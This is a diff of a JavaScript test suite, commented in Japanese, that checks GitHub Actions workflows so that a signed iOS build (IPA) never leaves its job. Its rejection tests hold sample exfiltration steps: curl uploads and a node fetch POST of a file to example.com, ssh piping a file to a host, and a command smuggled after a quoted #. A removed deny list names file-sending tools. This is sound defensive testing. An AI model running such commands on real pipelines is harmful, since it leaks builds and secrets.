@@ -1,5 +1,6 @@
 import assert from 'node:assert/strict';
 import { spawnSync } from 'node:child_process';
+import { createHash } from 'node:crypto';
 import { copyFileSync, existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
@@ -167,27 +168,33 @@ function pathsOf(step, text) {
   }
   return values.map(x => x.replace(/^['"]|['"]$/g, '').replace(/\$\{\{\s*env\.(\w+)\s*\}\}/g, (ref, key) => text.match(new RegExp(`^\\s*${key}:\\s*(.+)$`, 'm'))?.[1] ?? ref));
 }
-// コメントを落とす。コメントの中の言葉では、合格にも不合格にもしない
-const withoutComments = text => text.split('\n').map(line => line.replace(/(^|\s)#.*$/, '$1').trimEnd()).join('\n');
+// 行の全部がコメントの物だけ落とす。行の途中の # は、引用の中かもしれないので残す
+const withoutComments = text => text.split('\n').filter(line => !/^\s*#/.test(line)).join('\n');
 function jobsOf(text) {
   const jobs = [];
   for (const line of text.slice(text.search(/^jobs:/m)).split('\n').slice(1)) {
-    const name = line.match(/^  ["']?([\w-]+)["']?:/)?.[1];
+    const name = line.match(/^ {2}["']?([\w-]+)["']?:/)?.[1];
     if (name) jobs.push({ name, text: '' });
     else if (jobs.length) jobs.at(-1).text += `${line}\n`;
   }
   return jobs;
 }
 const makesIpa = job => /fastlane\s+ios\s|\.ipa\b|xcarchive|exportArchive/.test(job);
+// IPA は macOS でしか作れない。Linux と言い切れない job は全部、作る job と見なす
+const mayMakeIpa = job => makesIpa(job) || !/^ {4}runs-on: ubuntu-latest$/m.test(job);
+// シミュレーター用のアプリだけを作る job
+const simulatorJobs = ['maestro-smoke.yml:ios-simulator'];
 // IPA を作る job に置いてよい action。ファイルを外へ出せる物は入れない
 const ipaJobActions = ['actions/checkout', 'pnpm/action-setup', 'actions/setup-node', 'ruby/setup-ruby', 'google-github-actions/auth'];
-// IPA かその置き場に触ってよい行。ここに無い触り方（写す・固める・変数に入れる）は落とす
-const ipaLines = [
-  'unzip -q build/ios/equus-anatomy.ipa -d "$DIR"',
-  'npx -y firebase-tools@14.16.0 appdistribution:distribute build/ios/equus-anatomy.ipa \\',
-  "if: env.DRY_RUN != 'true' && steps.current.outputs.current == 'true' && env.TO_STORES == 'true' && hashFiles('build/ios/equus-anatomy-appstore.ipa') != ''",
-];
-const sendsFile = /\bgh\s+(release|gist|api)\b|\b(curl|wget|aws|gsutil|gcloud|rclone|scp|sftp|rsync|wrangler|tar|zip|ditto|base64)\b|\bgit\s+(push|add)\b|ACTIONS_RUNTIME/;
+// 先頭は steps より前（runs-on や env）、その後は step を1つずつ。コメントも空行もそのまま見る
+const piecesOf = job => job.trimEnd().split(/\n(?= {6}- )/);
+const digestOf = piece => createHash('sha256').update(piece.trimEnd()).digest('hex').slice(0, 16);
+// 見て許した step の指紋。禁止の言葉を並べると、知らない送り方（node の中、別の script や lane、ssh）が通るので、
+// 一字でも違う step は全部止める。firebase-tools の版を上げた時やコメントを直した時も落ちる。
+// 落ちたら、その step が IPA を外へ送らず残さない事を差分で見てから、表示された指紋に替える
+const { files: allowedFiles, ...allowedPieces } = JSON.parse(readFileSync(path.join(source, '.github/ci/ipa-steps.json'), 'utf8'));
+// IPA ができた後に動くファイル。step が同じでも、中身が変われば外へ送れる
+const ipaFiles = ['fastlane/Fastfile', 'scripts/deliver-current.sh', 'scripts/fad-release.mjs'];
 // どの job でも、外に残してよい path はこれだけ
 const keptPaths = [
   'playwright-report', 'test-results',
@@ -198,22 +205,25 @@ const keptPaths = [
   'r2g/flutter/build/web/**', 'r2g/kmp/composeApp/build/reports/tests/testDebugUnitTest/**',
   'r2g/kmp/composeApp/build/outputs/apk/debug/composeApp-debug.apk', 'r2g/kmp/composeApp/build/dist/wasmJs/productionExecutable/**',
 ];
-const masked = /2>&1 \| sed -E 's#https\?:\/\/\[\^\[:space:\]\]\+#<url 省略>#g'$/;
+const masked = /^(?:(?!\s#).)*2>&1 \| sed -E 's#https\?:\/\/\[\^\[:space:\]\]\+#<url 省略>#g'$/;
 
 /** 決まりに合わない所を全部返す。空なら合格 */
-function deliveryProblems(raw) {
+function deliveryProblems(file, raw) {
   const text = withoutComments(raw), problems = [];
-  for (const { name, text: job } of jobsOf(text)) {
-    if (makesIpa(job)) {
-      for (const line of job.split('\n').map(x => x.trim())) {
-        if (/["']?\buses\b["']?\s*:/.test(line)) {
-          const action = line.match(/^(?:- )?uses: ([\w.-]+\/[\w./-]+)@[\w.]+$/)?.[1];
-          if (!ipaJobActions.includes(action)) problems.push(`${name}: 許していない action: ${line}`);
-        }
-        if (/\.ipa\b|xcarchive|build\/ios/i.test(line) && !ipaLines.includes(line)) problems.push(`${name}: 許していない IPA の触り方: ${line}`);
-        if (sendsFile.test(line)) problems.push(`${name}: 外へ出せるコマンド: ${line}`);
+  for (const { name, text: job } of jobsOf(raw)) {
+    const id = `${file}:${name}`;
+    if (!mayMakeIpa(job) || (simulatorJobs.includes(id) && !makesIpa(job))) continue;
+    if (/^defaults:|BASH_ENV/m.test(raw)) problems.push(`${id}: step の動き方を外から変えている`);
+    for (const piece of piecesOf(job)) {
+      const digest = digestOf(piece);
+      if (!Object.hasOwn(allowedPieces[id] ?? {}, digest)) problems.push(`${id}: 許していない step: ${digest}\n${piece}`);
+      for (const line of piece.split('\n').filter(x => /\buses\b["']?\s*:/.test(x))) {
+        const action = line.trim().match(/^(?:- )?uses: ([\w.-]+\/[\w./-]+)@[\w.]+(?: #.*)?$/)?.[1];
+        if (!ipaJobActions.includes(action)) problems.push(`${id}: 許していない action: ${line.trim()}`);
       }
     }
+  }
+  for (const { name, text: job } of jobsOf(text)) {
     for (const step of stepsUsing(job, /uses["']?\s*:\s*["']?actions\/(upload-artifact|cache(\/\w+)?)@/)) {
       if (!/^\s*path:/m.test(step)) { problems.push(`${name}: path を読めない`); continue; }
       for (const value of pathsOf(step, text)) if (!keptPaths.includes(value)) problems.push(`${name}: 許していない path: ${value}`);
@@ -232,10 +242,20 @@ const readWorkflow = file => readFileSync(path.join(workflows, file), 'utf8');
 
 test('IPA stays in its job and distribution logs are masked in every workflow', () => {
   const files = readdirSync(workflows).filter(x => /\.ya?ml$/.test(x));
-  for (const file of files) assert.deepEqual(deliveryProblems(readWorkflow(file)), [], file);
+  for (const file of files) assert.deepEqual(deliveryProblems(file, readWorkflow(file)), [], file);
   // 見分けが外れて、何も見ずに通るのを防ぐ
-  assert.deepEqual(files.flatMap(file => jobsOf(withoutComments(readWorkflow(file))).filter(x => makesIpa(x.text)).map(x => `${file}:${x.name}`)).sort(),
-    ['deliver.yml:ios', 'ios-testflight.yml:ios', 'store-build.yml:ios']);
+  const jobs = files.flatMap(file => jobsOf(readWorkflow(file)).filter(x => makesIpa(withoutComments(x.text))).map(x => `${file}:${x.name}`)).sort();
+  assert.deepEqual(jobs, ['deliver.yml:ios', 'ios-testflight.yml:ios', 'store-build.yml:ios']);
+  assert.deepEqual(Object.fromEntries(ipaFiles.map(file => [file, digestOf(readFileSync(path.join(source, file), 'utf8'))])), allowedFiles);
+  // ここに無いファイルを、IPA を作る job から動かさない
+  const beforeIpa = ['scripts/build-number.sh', '.github/ci/run.mjs'];
+  for (const id of jobs) {
+    const job = withoutComments(jobsOf(readWorkflow(id.split(':')[0])).find(x => x.name === 'ios').text);
+    for (const file of job.match(/(?:scripts|\.github\/ci)\/[\w-]+\.\w+/g)) assert.ok([...ipaFiles, ...beforeIpa].includes(file), `${id}: ${file}`);
+  }
+  // 使わなくなった指紋を残さない
+  const used = jobs.map(id => [id, piecesOf(jobsOf(readWorkflow(id.split(':')[0])).find(x => x.name === 'ios').text).map(digestOf).sort()]);
+  assert.deepEqual(Object.entries(allowedPieces).map(([id, list]) => [id, Object.keys(list).sort()]), used);
 });
 
 test('every known way to take the IPA out of its job is rejected', () => {
@@ -257,15 +277,33 @@ test('every known way to take the IPA out of its job is rejected', () => {
     cache: '      - uses: actions/cache/save@v4\n        with:\n          path: dist\n          key: x\n',
     curl: '      - run: curl -T dist/app https://example.com\n',
     copy: '      - run: cp build/ios/equus-anatomy.ipa dist/app\n',
+    'inside node': `      - run: node -e "fetch('https://example.com',{method:'POST',body:require('fs').readFileSync(process.env.F)})"\n`,
+    'new script': '      - run: bash scripts/keep.sh\n',
+    ssh: '      - run: ssh host "cat > app" < "$F"\n',
+    'new lane': '      - run: bundle exec fastlane ios keep\n',
+    'after a quoted #': '      - run: echo "a # b"; node keep.mjs\n',
   };
   for (const [name, step] of Object.entries(ways)) {
-    assert.notDeepEqual(deliveryProblems(deliver.replace(anchor, () => step + anchor)), [], name);
+    assert.notDeepEqual(deliveryProblems('deliver.yml', deliver.replace(anchor, () => step + anchor)), [], name);
+  }
+  // 許した step の中に書き足した物、step の外、別の job に移した物も止める
+  const edited = {
+    'appended line': deliver.replace('          rm -rf "$DIR"\n', x => `${x}          node keep.mjs\n`),
+    'after a # in quotes': deliver.replace('          rm -rf "$DIR"\n', '          rm -rf "$DIR" " # "; node keep.mjs\n'),
+    container: deliver.replace('    runs-on: macos-latest\n', x => `${x}    container: x\n`),
+    shell: deliver.replace('\njobs:\n', '\ndefaults:\n  run:\n    shell: keep {0}\n\njobs:\n'),
+    'other macOS job': `${deliver}\n  keep:\n    runs-on: macos-latest\n    steps:\n      - run: node keep.mjs\n`,
+    'runner in a variable': `${deliver}\n  keep:\n    runs-on: \${{ vars.X }}\n    steps:\n      - run: node keep.mjs\n`,
+  };
+  for (const [name, text] of Object.entries(edited)) {
+    assert.notEqual(text, deliver, name);
+    assert.notDeepEqual(deliveryProblems('deliver.yml', text), [], name);
   }
   // IPA を作らない job でも、許した path のほかは残せない
   const android = '      - name: Verify APK signature\n';
   assert.equal(deliver.split(android).length, 2);
   for (const value of ['build/ios', '.', '**/*.ipa', '.device-sync', '${{ env.NOWHERE }}']) {
-    assert.notDeepEqual(deliveryProblems(deliver.replace(android, () => upload(value) + android)), [], value);
+    assert.notDeepEqual(deliveryProblems('deliver.yml', deliver.replace(android, () => upload(value) + android)), [], value);
   }
 });
 
@@ -278,17 +316,19 @@ test('an unmasked or failure-hiding distribution is rejected', () => {
       let seen = 0;
       const replaceNth = by => { seen = 0; return text.replaceAll(mask, () => (seen++ === n ? by : mask)); };
       for (const by of ['', mask.replace(' 2>&1', ''), ` 2>&1 | tee log${mask.replace(' 2>&1', '')} | cat log`, ` #${mask}`]) {
-        assert.notDeepEqual(deliveryProblems(replaceNth(by)), [], `${file} #${n}: ${by}`);
+        assert.notDeepEqual(deliveryProblems(file, replaceNth(by)), [], `${file} #${n}: ${by}`);
       }
     }
-    assert.notDeepEqual(deliveryProblems(text.replace(/set -(euo|o) pipefail/g, 'set -e')), [], file);
+    assert.notDeepEqual(deliveryProblems(file, text.replace(/set -(euo|o) pipefail/g, 'set -e')), [], file);
   }
 });
 
 test('deliver sends nothing on a dry run or when a newer delivery exists', () => {
   const text = withoutComments(readWorkflow('deliver.yml'));
-  const sends = text.split(/^ {6}- /m).filter(x => /appdistribution:distribute|fad-release\.mjs|testflight_internal|play_internal/.test(x));
+  const sends = text.slice(text.search(/^jobs:/m)).split(/^ {6}- /m).filter(x => /appdistribution:distribute|fad-release\.mjs|testflight_internal|play_internal/.test(x));
   assert.equal(sends.length, 6);
+  // 確かめるだけの実行では、Apple 側に何も作らない
+  for (const name of ['PROVISION', 'ALLOW_NEW_PROFILE']) assert.match(text, new RegExp(`^ +${name}: \\$\\{\\{ inputs\\.provision_ios == true && inputs\\.dry_run != true`, 'm'));
   for (const step of sends) {
     const condition = step.match(/^ {8}if: (.*)$/m)?.[1] ?? '';
     assert.ok(condition.startsWith("env.DRY_RUN != 'true' && steps.current.outputs.current == 'true'"), step);
@@ -296,9 +336,51 @@ test('deliver sends nothing on a dry run or when a newer delivery exists', () =>
   }
   for (const step of stepsUsing(text, /uses:\s*actions\/upload-artifact@/)) assert.match(step, /if: env\.DRY_RUN != 'true'/);
   // PR の実行は必ず dry run。ストアへは、人が prod と stores を選んだ時だけ
-  assert.match(text, /^  DRY_RUN: \$\{\{ github\.event_name == 'pull_request' \|\| inputs\.dry_run == true \}\}$/m);
-  assert.match(text, /^  TO_STORES: \$\{\{ inputs\.target == 'prod' && inputs\.stores == true \}\}$/m);
-  assert.match(text, /^  TARGET: \$\{\{ inputs\.target \|\| 'prod' \}\}$/m);
+  assert.match(text, /^ {2}DRY_RUN: \$\{\{ github\.event_name == 'pull_request' \|\| inputs\.dry_run == true \}\}$/m);
+  assert.match(text, /^ {2}TO_STORES: \$\{\{ inputs\.target == 'prod' && inputs\.stores == true \}\}$/m);
+  assert.match(text, /^ {2}TARGET: \$\{\{ inputs\.target \|\| 'prod' \}\}$/m);
+});
+
+test('a PR that changes a delivery script runs the dry run', () => {
+  const text = withoutComments(readWorkflow('deliver.yml'));
+  const paths = text.match(/^ {2}pull_request:\n(?: {4}.*\n)+/m)[0].match(/^ {6}- .*$/gm).map(x => x.slice(8));
+  const used = [...new Set(text.slice(text.search(/^jobs:/m)).match(/(?:scripts|\.github\/ci)\/[\w-]+\.\w+/g)), 'scripts/fad-app.mjs', 'fastlane/Fastfile'];
+  assert.ok(used.length > 6);
+  for (const file of used) assert.ok(paths.some(x => path.matchesGlob(file, x)), file);
+});
+
+// workflow の step の run を取り出す
+function runOf(file, name) {
+  const step = readWorkflow(file).split(/^ {6}- /m).find(x => x.startsWith(`name: ${name}\n`));
+  return step.slice(step.indexOf('run: |\n') + 7).split('\n').filter(x => /^ {10}|^$/.test(x)).map(x => x.slice(10)).join('\n');
+}
+
+test('preflight is red when nothing could be checked, and green only for a usable dry run', t => {
+  const dir = realpathSync(mkdtempSync(path.join(os.tmpdir(), 'equus-verdict-')));
+  t.after(() => rmSync(dir, { recursive: true, force: true }));
+  const run = (missing, DRY_RUN, GOOGLE) => {
+    for (const name of ['output', 'summary']) writeFileSync(path.join(dir, name), '');
+    writeFileSync(path.join(dir, 'missing'), missing);
+    const r = spawnSync('bash', ['-e', '-c', runOf('deliver.yml', 'Stop unless everything is ready')], { encoding: 'utf8', env: {
+      PATH: process.env.PATH, DRY_RUN, GOOGLE, DELIVER_MISSING: path.join(dir, 'missing'), GITHUB_OUTPUT: path.join(dir, 'output'), GITHUB_STEP_SUMMARY: path.join(dir, 'summary') } });
+    return [r.status, readFileSync(path.join(dir, 'output'), 'utf8').trim().split('\n').join(' ')];
+  };
+  assert.deepEqual(run('', 'false', 'success'), [0, 'android_ready=true ios_ready=true']);
+  assert.deepEqual(run('ios\tx\n', 'false', 'success'), [1, 'android_ready=true ios_ready=false']);
+  assert.deepEqual(run('ios\tx\n', 'true', 'skipped'), [0, 'android_ready=true ios_ready=false']);
+  assert.deepEqual(run('', 'true', 'failure'), [1, 'android_ready=false ios_ready=false']);
+});
+
+test('the device list is remembered only after iOS was delivered', () => {
+  const sync = withoutComments(readWorkflow('ios-device-sync.yml')), deliver = withoutComments(readWorkflow('deliver.yml'));
+  assert.doesNotMatch(sync, /cache\/save/);
+  assert.match(sync, /-f device_digest="\$DIGEST"/);
+  const record = jobsOf(deliver).find(x => x.name === 'record-devices').text;
+  assert.match(record, /needs\.ios\.outputs\.delivered == 'true'/);
+  // 保存する側と探す側で、キーと path が揃っている
+  assert.match(record, /key: fad-devices-v2-\$\{\{ inputs\.device_digest \}\}/);
+  assert.match(sync, /key: fad-devices-v2-\$\{\{ steps\.devices\.outputs\.digest \}\}/);
+  for (const text of [sync, record]) assert.match(text, /path: \.device-sync\/devices\.hmac/);
 });
 
 // 偽の gh・git を置いて、配布の前の確かめを実際に動かす
